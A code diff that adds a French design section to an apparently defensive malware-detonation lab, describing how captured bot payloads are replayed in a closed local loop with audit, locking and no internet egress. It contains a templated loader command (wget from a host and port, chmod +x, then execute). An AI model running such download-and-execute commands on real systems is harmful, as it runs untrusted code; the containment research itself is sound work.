@@ -87,6 +87,27 @@ détone à la main pour voir ce qui se passe.
 - **Frontière** : l'exécution reste le geste EXPLICITE (jamais automatique) ; la collecte (Partie A)
   reste, elle, systématique.
 
+### Mécanisme concret (rétro-ingénierie du chemin existant, 13/12)
+
+Rien de neuf côté exécution : on réutilise le chemin `passer_rejeu` + `_tirer_catalogue` (#4655), déjà
+confiné et relu. Une détonation = un passage de rejeu dont la session synthétisée fait TÉLÉCHARGER puis
+EXÉCUTER la charge choisie.
+- **Résolution SHA → origine** (côté devicelab, verbe root, JAMAIS exposée à l'UI) : la charge est
+  `charge` = son `sha256` (ce que liste `GET /charges`). Le ctl root retrouve le passage du banc qui
+  porte `charges/<sha>.zip`, lit son `flux.jsonl` pour la ligne `verdict:"relaye"` correspondante et en
+  tire `(hôte, port, nom)`. L'IP reste côté root ; l'UI ne voit que le sha et le nom masqué.
+- **Session synthétisée** : une session `.jsonl` d'une commande chargeur
+  `wget http://<hôte>:<port>/…/<nom> ; chmod +x <nom> ; ./<nom>`. `_charges_de_session` l'extrait,
+  `_tirer_catalogue` appelle `catalogue-tirer ID HÔTE PORT NOM` (déjà existant : copie la charge
+  relayée du banc, même hôte/port/nom/taille, dans `passages/<ID>/catalogue/<nom>`), et le puits la
+  sert HORS LIGNE au clone. Le clone détone ; `_duree_observation` tient la vie du clone pour la suite
+  de la chaîne. Mode de rapport dédié `detonation` (miroir de `rejeu_simule`).
+- **Garde-fous** : gk6 uniquement (marqueur `/etc/secubox/devicelab/banc`, déjà vérifié par les autres
+  verbes) ; `charge_ok`/`id_ok`/`hote_ok`/`port_ok` revalidés ; un seul passage à la fois (verrou
+  d'armement) ; une ligne d'audit root au dépôt et à la détonation (sha, modèle), adresses masquées.
+- **Boucle locale** : relais Tor ÉTEINT pour ce passage (le puits répond localement, cf. ci-dessous) ;
+  aucune sortie Internet n'est nécessaire à la détonation (la charge vient du catalogue du banc).
+
 ### Boucle LOCALE par défaut (arbitrage 13/12)
 La détonation tourne en BOUCLE LOCALE FERMÉE : le puits répond localement au C2 ET à la DHT du clone
 (simulateur + répondeur DHT privé V4 déjà en place). Le bot détoné est donc ACTIF et RÉPOND, déroule
